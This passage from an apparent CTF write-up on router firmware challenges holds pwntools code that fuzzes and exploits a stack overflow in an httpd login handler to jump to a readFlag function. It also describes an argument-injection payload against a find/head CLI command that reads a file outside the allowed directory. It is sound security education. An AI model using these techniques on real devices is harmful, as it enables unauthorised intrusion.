+<p>Now, I could've went ahead and calculated it like an educated person, but I just wrote a fuzzer that will find me the offset. (this reminds me of this <a rel="external" href="https://xkcd.com/1319/">XKCD</a>)</p>
+<p>here's the code for my fuzzer:</p>
+<pre class="giallo" style="color-scheme: light dark; color: light-dark(#3C3836, #EBDBB2); background-color: light-dark(#F2E5BC, #1D2021);" ><code data-lang="python"><span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">from</span><span> pwn</span><span style="color: light-dark(#9D0006, #FB4934);"> import</span><span style="color: light-dark(#427B58, #8EC07C);"> *</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>elf</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#076678, #83A598);"> ELF</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">./_new_fw.bin.extracted/jffs2-root/bin/httpd</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span>context</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span>binary</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span> elf</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span>path</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">def</span><span style="color: light-dark(#427B58, #8EC07C);"> login</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#076678, #83A598);">offset</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#076678, #83A598);"> content_length</span><span style="color: light-dark(#427B58, #8EC07C);">=</span><span style="color: light-dark(#8F3F71, #D3869B);">200</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">    with</span><span style="color: light-dark(#076678, #83A598);"> remote</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">localhost</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#8F3F71, #D3869B);"> 10080</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#9D0006, #FB4934);"> as</span><span> io</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span>        header</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#7C6F64, #A89984);"> (</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">            &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">POST /login HTTP/1.1</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">            &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Host: localhost:10080</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">            &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Content-Type: application/x-www-form-urlencoded</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">            f</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Content-Length: </span><span style="color: light-dark(#8F3F71, #D3869B);">{</span><span>content_length</span><span style="color: light-dark(#8F3F71, #D3869B);">}</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">        )</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>        body</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#7C6F64, #A89984);"> (</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">            &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">user=admin&amp;pass=notcomplexjustnotguessable</span><span style="color: light-dark(#8F3F71, #D3869B);">\0</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#427B58, #8EC07C);"> +</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">            &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">A</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#427B58, #8EC07C);"> *</span><span> offset</span><span style="color: light-dark(#427B58, #8EC07C);"> +</span></span>
+<span class="giallo-l"><span style="color: light-dark(#076678, #83A598);">            p32</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">elf</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#504945, #D5C4A1);">sym</span><span style="color: light-dark(#7C6F64, #A89984);">[</span><span style="color: light-dark(#7C6F64, #A89984);">&#39;</span><span style="color: light-dark(#79740E, #B8BB26);">readFlag</span><span style="color: light-dark(#7C6F64, #A89984);">&#39;</span><span style="color: light-dark(#7C6F64, #A89984);">]</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">decode</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">        )</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>        payload</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#7C6F64, #A89984);"> (</span><span>header</span><span style="color: light-dark(#427B58, #8EC07C);"> +</span><span> body</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">encode</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#427B58, #8EC07C);"> +</span><span style="color: light-dark(#9D0006, #FB4934);"> b</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>        io</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">send</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">payload</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>        response</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span> io</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">clean</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">replace</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#9D0006, #FB4934);">b</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#9D0006, #FB4934);"> b</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">decode</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">        if</span><span style="color: light-dark(#7C6F64, #A89984);"> &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">cyctf</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#9D0006, #FB4934);"> in</span><span> response</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span style="color: light-dark(#AF3A03, #FE8019);">            print</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#9D0006, #FB4934);">f</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Response:</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#8F3F71, #D3869B);">{</span><span style="color: light-dark(#504945, #D5C4A1);">response</span><span style="color: light-dark(#8F3F71, #D3869B);">}</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">            return</span><span style="color: light-dark(#8F3F71, #D3869B);"> False</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">    return</span><span style="color: light-dark(#8F3F71, #D3869B);"> True</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">def</span><span style="color: light-dark(#427B58, #8EC07C);"> main</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">    for</span><span> i</span><span style="color: light-dark(#9D0006, #FB4934);"> in</span><span style="color: light-dark(#AF3A03, #FE8019);"> range</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#8F3F71, #D3869B);">1</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#8F3F71, #D3869B);"> 100</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">        if</span><span style="color: light-dark(#9D0006, #FB4934);"> not</span><span style="color: light-dark(#076678, #83A598);"> login</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">i</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span style="color: light-dark(#AF3A03, #FE8019);">            print</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#9D0006, #FB4934);">f</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Offset: </span><span style="color: light-dark(#8F3F71, #D3869B);">{</span><span style="color: light-dark(#504945, #D5C4A1);">i</span><span style="color: light-dark(#8F3F71, #D3869B);">}</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">            break</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">if</span><span style="color: light-dark(#8F3F71, #D3869B);"> __name__</span><span style="color: light-dark(#427B58, #8EC07C);"> ==</span><span style="color: light-dark(#7C6F64, #A89984);"> &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">__main__</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span style="color: light-dark(#076678, #83A598);">    main</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span></code></pre>
+<p>And the output:
+<img src="https://hegz.io/writeups/lbr/image-25.png" alt="" loading="lazy" decoding="async" /></p>
+<details>
+<summary>Using IDA to find the offset</summary>
+<p>We can easily find the offset in IDA from the stack view. Simply double-click on the stack variable buf, and you will see its offset from the base pointer <code>var_s0</code> in hexadecimal next to it. By adding 4 bytes to this value, we can obtain our offset.
+<img src="https://hegz.io/writeups/lbr/image-27.png" alt="" loading="lazy" decoding="async" />
+<code>var_s0</code> is the base pointer and <code>var_s4</code> is the return address:
+<img src="https://hegz.io/writeups/lbr/image-28.png" alt="" loading="lazy" decoding="async" /></p>
+</details>
+So, we can just run our exploit with the offset `45` against the remote server to get the flag, here's the final exploit:
+<pre class="giallo" style="color-scheme: light dark; color: light-dark(#3C3836, #EBDBB2); background-color: light-dark(#F2E5BC, #1D2021);" ><code data-lang="python"><span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">from</span><span> pwn</span><span style="color: light-dark(#9D0006, #FB4934);"> import</span><span style="color: light-dark(#427B58, #8EC07C);"> *</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>elf</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#076678, #83A598);"> ELF</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">./_new_fw.bin.extracted/jffs2-root/bin/httpd</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span>context</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span>binary</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span> elf</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span>path</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">def</span><span style="color: light-dark(#427B58, #8EC07C);"> login</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#076678, #83A598);">offset</span><span style="color: light-dark(#427B58, #8EC07C);">=</span><span style="color: light-dark(#8F3F71, #D3869B);">45</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#076678, #83A598);"> content_length</span><span style="color: light-dark(#427B58, #8EC07C);">=</span><span style="color: light-dark(#8F3F71, #D3869B);">200</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">:</span></span>
+<span class="giallo-l"><span>    io</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#076678, #83A598);"> remote</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">cyctf23-11acfb59ca02-low-budget-router-ma-0.chals.io</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#8F3F71, #D3869B);"> 443</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#076678, #83A598);"> ssl</span><span style="color: light-dark(#427B58, #8EC07C);">=</span><span style="color: light-dark(#8F3F71, #D3869B);">True</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span>    header</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#7C6F64, #A89984);"> (</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">        &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">POST /login HTTP/1.1</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">        &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Host: localhost:10080</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">        &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Content-Type: application/x-www-form-urlencoded</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">        f</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span><span style="color: light-dark(#79740E, #B8BB26);">Content-Length: </span><span style="color: light-dark(#8F3F71, #D3869B);">{</span><span>content_length</span><span style="color: light-dark(#8F3F71, #D3869B);">}</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#79740E, #B8BB26);">&quot;</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">    )</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>    body</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#7C6F64, #A89984);"> (</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">        &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">user=admin&amp;pass=notcomplexjustnotguessable</span><span style="color: light-dark(#8F3F71, #D3869B);">\0</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#427B58, #8EC07C);"> +</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">        &quot;</span><span style="color: light-dark(#79740E, #B8BB26);">A</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#427B58, #8EC07C);"> *</span><span> offset</span><span style="color: light-dark(#427B58, #8EC07C);"> +</span></span>
+<span class="giallo-l"><span style="color: light-dark(#076678, #83A598);">        p32</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">elf</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#504945, #D5C4A1);">sym</span><span style="color: light-dark(#7C6F64, #A89984);">[</span><span style="color: light-dark(#7C6F64, #A89984);">&#39;</span><span style="color: light-dark(#79740E, #B8BB26);">readFlag</span><span style="color: light-dark(#7C6F64, #A89984);">&#39;</span><span style="color: light-dark(#7C6F64, #A89984);">]</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">decode</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span style="color: light-dark(#7C6F64, #A89984);">    )</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>    payload</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span style="color: light-dark(#7C6F64, #A89984);"> (</span><span>header</span><span style="color: light-dark(#427B58, #8EC07C);"> +</span><span> body</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">encode</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#427B58, #8EC07C);"> +</span><span style="color: light-dark(#9D0006, #FB4934);"> b</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span></span>
+<span class="giallo-l"><span>    io</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">send</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#504945, #D5C4A1);">payload</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span>    resp</span><span style="color: light-dark(#427B58, #8EC07C);"> =</span><span> io</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">clean</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#8F3F71, #D3869B);">1</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">replace</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#9D0006, #FB4934);">b</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#8F3F71, #D3869B);">\r</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">,</span><span style="color: light-dark(#9D0006, #FB4934);">b</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#8F3F71, #D3869B);">\n</span><span style="color: light-dark(#7C6F64, #A89984);">&quot;</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">decode</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span>    io</span><span style="color: light-dark(#7C6F64, #A89984);">.</span><span style="color: light-dark(#076678, #83A598);">close</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span>
+<span class="giallo-l"><span style="color: light-dark(#9D0006, #FB4934);">    return</span><span> resp</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span style="color: light-dark(#AF3A03, #FE8019);">print</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#076678, #83A598);">login</span><span style="color: light-dark(#7C6F64, #A89984);">(</span><span style="color: light-dark(#7C6F64, #A89984);">)</span><span style="color: light-dark(#7C6F64, #A89984);">)</span></span></code></pre>
+<p>And, we get the flag!
+<img src="https://hegz.io/writeups/lbr/image-26.png" alt="" loading="lazy" decoding="async" /></p>
+<h2 id="challenge-3-management-console">Challenge 3 - Management Console</h2>
+<p><img src="https://hegz.io/writeups/lbr/image-34.png" alt="" loading="lazy" decoding="async" /></p>
+<p>The third challenge has the <code>rev</code> tag, so we will probably do even more reversing, sounds fun so let's first start with connecting to the remote instance that we are provided using snicat (which is a clone of netcat by the ctfd team except Its encrypted).
+<img src="https://hegz.io/writeups/lbr/image-30.png" alt="" loading="lazy" decoding="async" /></p>
+<p>On attempting to log in, It seems that I have to input the correct username and password, so let's start the initial reversing!</p>
+<p>If you remember, we found a couple of binaries that were interesting in the <code>/bin</code> directory, and one of them was <code>clid</code>, this could be a good starting point for us, so I loaded it in IDA and found the main function to be setting up a multi-threaded server that handles incoming client connections through a function called <code>handleClient</code>.</p>
+<p>So I went ahead to that function and found that it basically checks If a user is authenticated using the <code>authenticate()</code> function, Authenticated users are then given an "interactive shell" through the <code>interactiveShell()</code> function.
+<img src="https://hegz.io/writeups/lbr/image-31.png" alt="" loading="lazy" decoding="async" /></p>
+<p>Before checking that <code>interactiveShell()</code> function, I decided to check the authentication logic, however, It seems that the logic is implemented in an external function called <code>doAuthentication()</code>.
+<img src="https://hegz.io/writeups/lbr/image-32.png" alt="" loading="lazy" decoding="async" /></p>
+<p>I used readelf to check the library dependencies (If you know a better way to do this in IDA please let me know in the comments)
+<img src="https://hegz.io/writeups/lbr/image-33.png" alt="" loading="lazy" decoding="async" /></p>
+<p>From the readelf output, I could find two interesting external libraries, <code>libcli_functions.so</code> and <code>libcli_helpers.so</code> so I went to the <code>/lib</code> directory and found them, after loading <code>libcli_function.so</code> in IDA, I could find the definition of the <code>doAuthentication()</code> function.
+<img src="https://hegz.io/writeups/lbr/image-35.png" alt="" loading="lazy" decoding="async" /></p>
+<p>Going back to our snicat connection and entering these credentials, I was successfully logged in and found myself in some sort of interactive shell, so I instinctively ran <code>help</code> with high hopes, and luckily, I got some help text.
+<img src="https://hegz.io/writeups/lbr/image-36.png" alt="" loading="lazy" decoding="async" /></p>
+<p>At this point, commands like <code>readflag</code> no longer surprise me, but driven by curiosity, I tried to run it anyway, because, as they say, curiosity killed the cat.
+<img src="https://hegz.io/writeups/lbr/image-37.png" alt="" loading="lazy" decoding="async" /></p>
+<p>I will leave the YouTube link as an exercise for the reader --&gt; <a rel="external" href="https://www.youtube.com/watch?v=dQw4w9WgXcQo">https://www.youtube.com/watch?v=dQw4w9WgXcQo</a></p>
+<p>I also tested the rest of the commands in the help text of the CLI but could find nothing of interest.
+<img src="https://hegz.io/writeups/lbr/image-38.png" alt="" loading="lazy" decoding="async" /></p>
+<p>It seems we are locked in some sort of jail, I wasn't really sure on where to go from there, part of me wanted to try escaping that jail and another part thought that this may be a rabbit hole, so I decided to play the sure game and do more reverse engineering and see what we end up with.</p>
+<p>I went back to the <code>clid</code> binary in IDA and had a look at the implementation of the <code>interactiveShell()</code> function, I could find the logic responsible for handling each of the commands in the shell.
+<img src="https://hegz.io/writeups/lbr/image-39.png" alt="" loading="lazy" decoding="async" /></p>
+<p>and surprisignly, I found two undocumented functions that were not visible in the help text, the first function is <code>setdiag</code> (set diagnostics?) and the second one was <code>head</code>.</p>
+<p>I went to the <code>libcli_helpers.so</code> and started digging in their implementation.</p>
+<h3 id="dissecting-setdiag">dissecting setdiag()</h3>
+<ol>
+<li>This functions seems to toggle a boolean variable called <code>diag</code> in the <code>.bss</code> segment.</li>
+<li>This gloal variable <code>diag</code> seems to be referenced in the implementation of <code>ping</code>
+<img src="https://hegz.io/writeups/lbr/image-40.png" alt="" loading="lazy" decoding="async" /></li>
+</ol>
+<p>It seems that the <code>ping</code> function will work when we use the <code>setdiag</code> command, and the output of the ping command will be saved in <code>/tmp/ping_log</code>, so let's confirm this.
+<img src="https://hegz.io/writeups/lbr/image-42.png" alt="" loading="lazy" decoding="async" /></p>
+<p>We could successfully run the ping command, this seems promising, so I went ahead and started trying command injection as it seems to directly run ping with our argument using the custom function <code>execCmd()</code>.
+<img src="https://hegz.io/writeups/lbr/image-43.png" alt="" loading="lazy" decoding="async" /></p>
+<p>It seemed that there was some handling of command injection in place, so I decided to check the <code>execCmd()</code> function which is implemented in <code>libcli_helpers</code>.so`</p>
+<p>I couldn't find anything of interest in the <code>execCmd()</code> function except that it handles command injection, which makes sense.
+<img src="https://hegz.io/writeups/lbr/image-44.png" alt="" loading="lazy" decoding="async" /></p>
+<p>I decided to have a look at <code>head()</code> which is another undocumented function in the interactive shell.</p>
+<h3 id="dissecting-head">dissecting head()</h3>
+<p><img src="https://hegz.io/writeups/lbr/image-45.png" alt="" loading="lazy" decoding="async" /></p>
+<p>This function seems to take two arguments. The second argument is a path to a file within the <code>/tmp</code> directory, while the first argument is the number of lines it will print of that file using the <code>head</code> linux command, so let's test this out!
+<img src="https://hegz.io/writeups/lbr/image-46.png" alt="" loading="lazy" decoding="async" /></p>
+<p>I had a feeling that the <code>ping</code> command using <code>tee</code> to save Its output to <code>/tmp</code> is no mere coincidence, and we should somehow use that file with the <code>head</code> command to get the flag.</p>
+<p>I threw a bunch of stuff at the <code>head</code> command but nothing worked, It seemed to only accept files within <code>/tmp</code> and the flag should be at <code>/home/clid/flag.txt</code> so it was impossible to read the flag using <code>head</code> the intended way, but what about an unintended way?</p>
+<p>I started trying to inject stuff again. I knew that I couldn't inject commands with the usual <code>;</code> or <code>&amp;&amp;</code> tricks, so I thought about injecting arguments!</p>
+<p>We know that we have control of two arguments within the command: <code>find /tmp/ -user 1002 -type f -path %s -exec head -n%s \"{}\" \\;</code></p>
+<ol>
+<li>we control the path of the <code>find</code> command</li>
+<li>we control the number of lines printed from the <code>head</code> command</li>
+</ol>
+<p>I observed that the <code>head</code> command is executed only on the output of the <code>find</code> command, using the <code>-exec</code> argument. This means we are limited to specifying <code>/tmp/ping_log</code> as the second argument to ensure <code>head</code> executes. Consequently, it seemed logical for me to attempt injection into the first argument, which controls the number of lines fed into the <code>head</code> command.</p>
+<p>Another thing that I remembered is the fact that <code>head</code> works on multiple files like this:
+<img src="https://hegz.io/writeups/lbr/image-48.png" alt="" loading="lazy" decoding="async" /></p>
+<p>so, we can just specify the number of lines as usual and then add the path for the flag, and I got this payload: <code>head 3 /home/clid/flag.txt,/tmp/ping_log</code>
+<img src="https://hegz.io/writeups/lbr/image-49.png" alt="" loading="lazy" decoding="async" /></p>
+<p>Tadaaa!</p>
+<div class="box">
